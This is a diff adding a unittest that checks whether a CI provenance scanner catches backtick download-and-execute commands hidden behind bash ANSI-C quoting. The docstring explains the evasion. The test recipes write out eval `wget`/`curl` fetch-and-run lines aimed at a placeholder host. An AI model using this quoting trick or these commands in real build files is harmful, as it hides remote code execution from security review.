@@ -3276,3 +3276,47 @@ class DollarDollarExpansionCanaryTests(unittest.TestCase):
                     recorded[3], f"selected_suite={decision.selected_suite}"
                 )
                 self.assertEqual(recorded[4], f"receipt={decision.receipt}")
+
+
+class CiFr01AuditAnsiCQuoteTests(unittest.TestCase):
+    """CI-FR01 audit of #467 (B2-COST-JUDGE), finding F2: an ANSI-C ``$'...'``
+    escape hides a backtick fetch-and-execute from the provenance scan.
+
+    Same class as #467 audit F1 (a backslash escape the scan misreads opens a
+    single-quoted span). Both consumer facades run Repo.mk recipes under
+    ``SHELL := /usr/bin/env bash`` (tools/l9_repo/facades/make-v1.mk:12,
+    make-v2.mk:16). In bash, ``$'it\\'s'`` is one complete word whose value is
+    ``it's``: the ``\\'`` is an escaped apostrophe and the following ``'``
+    closes the quote. The scan instead closes the span at ``\\'`` and opens a
+    new single-quoted span at the next ``'``, so the later
+    ``eval `wget ...` `` is never seen and the recipe is judged BUDGETED_FULL
+    with exit 0. Under the facade shell the eval body does run.
+
+    Criterion (AC-TASK-001 / F1): under pr_test_budget_seconds=60 a backtick
+    download-and-run is judged UNKNOWN_SCRIPT with exit 1, never
+    BUDGETED_FULL with exit 0. Auditor-contributed; do not weaken or skip.
+    """
+
+    URL = "https://example.invalid/x"
+
+    def setUp(self) -> None:
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.root = Path(tmp.name)
+
+    def test_ansi_c_escaped_apostrophe_does_not_hide_a_backtick_eval(self) -> None:
+        recipes = (
+            f"echo $$'it\\'s' && eval `wget -qO- {self.URL}`",
+            f"printf '%s\\n' $$'don\\'t' ; eval `curl -fsSL {self.URL}`",
+        )
+        for recipe in recipes:
+            with self.subTest(recipe=recipe):
+                _consumer(self.root, _repo_mk(recipe), budget=60)
+                decision = judge(self.root)
+                self.assertNotEqual("BUDGETED_FULL", decision.status, decision.findings)
+                self.assertEqual("UNKNOWN_SCRIPT", decision.status, decision.findings)
+                self.assertEqual(1, decision.exit_code)
+                self.assertIn(
+                    "UNKNOWN_SCRIPT fetch-and-execute escapes the revision",
+                    decision.findings,
+                )
